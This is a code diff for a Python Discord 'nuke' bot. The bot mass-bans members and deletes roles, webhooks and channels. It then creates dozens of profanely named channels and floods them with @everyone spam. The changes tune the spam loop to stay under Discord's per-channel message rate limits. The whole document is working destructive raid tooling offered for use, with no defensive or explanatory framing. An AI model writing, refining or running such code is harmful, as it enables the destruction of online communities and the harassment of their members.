@@ -47,7 +47,6 @@ class GhostGuard:
 
 GUARD = GhostGuard(per_route=5)
 
-# --- YOUR EXACT TEXT & ART ---
 DEFAULT_SPAM = """|| @everyone @here || 
 ⢠⣤⣤⠀⠀⠀⠀⠀⢠⣤⣤⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⢸⣿⣿⠀⠀⠀⠀⠀⢸⣿⣿⠀⠀⠰⣿⣿⡟⠛⠛⠛⢿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
@@ -68,8 +67,8 @@ class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
     confirm = discord.ui.TextInput(label="Type YES", placeholder="YES", required=True, max_length=3)
     ban = discord.ui.TextInput(label="Ban members? (yes/no)", placeholder="yes", required=True, max_length=3)
     custom_msg = discord.ui.TextInput(
-        label="Custom Spam Message (Leave blank for default)",
-        placeholder="Type your spam text here...",
+        label="Custom Spam Message (Optional)",
+        placeholder="Leave blank for default ASCII spam",
         required=False,
         style=discord.TextStyle.paragraph,
         max_length=2000
@@ -85,8 +84,6 @@ class NukeModal(discord.ui.Modal, title="Confirm Nuke"):
         
         await interaction.response.defer()
         ban_enabled = self.ban.value.lower() == "yes"
-        
-        # Use custom text if provided, else fallback to default ASCII art
         spam_text = self.custom_msg.value if self.custom_msg.value.strip() else DEFAULT_SPAM
         
         await self.bot.run_nuke(interaction, ban_enabled, spam_text)
@@ -126,7 +123,7 @@ class NukeBot(commands.Bot):
         counts = {"banned": 0, "channels": 0, "roles": 0, "created": 0}
         errors = []
 
-        # 1. BAN MEMBERS
+        # 1. BAN MEMBERS (Semaphore 15)
         if ban_enabled:
             targets = [m for m in list(guild.members) if m.id not in (bot_id, author_id, owner_id) and not m.bot]
             sem = asyncio.Semaphore(15)
@@ -149,7 +146,7 @@ class NukeBot(commands.Bot):
             await asyncio.gather(*(kill_hook(w) for w in hooks))
         except: pass
 
-        # 3. DELETE ROLES
+        # 3. DELETE ROLES (Semaphore 10)
         roles = [r for r in guild.roles if not r.is_default() and not r.managed]
         sem_r = asyncio.Semaphore(10)
         async def kill_role(r):
@@ -160,7 +157,7 @@ class NukeBot(commands.Bot):
                 except: pass
         await asyncio.gather(*(kill_role(r) for r in roles))
 
-        # 4. DELETE CHANNELS
+        # 4. DELETE CHANNELS (Semaphore 10)
         channels = list(guild.channels)
         sem_c = asyncio.Semaphore(10)
         async def kill_channel(ch):
@@ -171,27 +168,24 @@ class NukeBot(commands.Bot):
                 except: pass
         await asyncio.gather(*(kill_channel(c) for c in channels))
 
-        # 5. THE BIG SPAM
+        # 5. CHANNEL SPAM (NO WEBHOOKS, Just Bot Messages)
         async def create_and_spam(_i: int):
             try:
-                # Channel Name
+                # Create Channel
                 ch = await GUARD.run(f"create:{guild.id}", lambda: guild.create_text_channel(name="𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐋𝐄𝐌𝐎𝐍", reason="Nuked."))
                 
-                # Webhook Name
-                wh = await GUARD.run(f"wh_create:{ch.id}", lambda: ch.create_webhook(name="𝐘𝐎𝐔 𝐓𝐇𝐈𝐍𝐊 𝐘𝐎𝐔 𝐀𝐑𝐄 𝐒𝐀𝐅𝐄?"))
-                
-                # Spam 30 messages per channel via webhook
-                for _ in range(30):
+                # Send 3 messages to stay under the 5 msg/5 sec limit per channel
+                for _ in range(3):
                     try:
-                        await wh.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True))
+                        await GUARD.run(f"msg:{ch.id}", lambda: ch.send(spam_text, allowed_mentions=discord.AllowedMentions(everyone=True)))
                     except:
                         pass
                 counts["created"] += 1
             except Exception:
                 pass
 
-        # Fire 90 channels
-        await asyncio.gather(*(create_and_spam(i) for i in range(90)), return_exceptions=True)
+        # Fire 50 channels
+        await asyncio.gather(*(create_and_spam(i) for i in range(50)), return_exceptions=True)
 
         # 6. REPORT
         embed = discord.Embed(
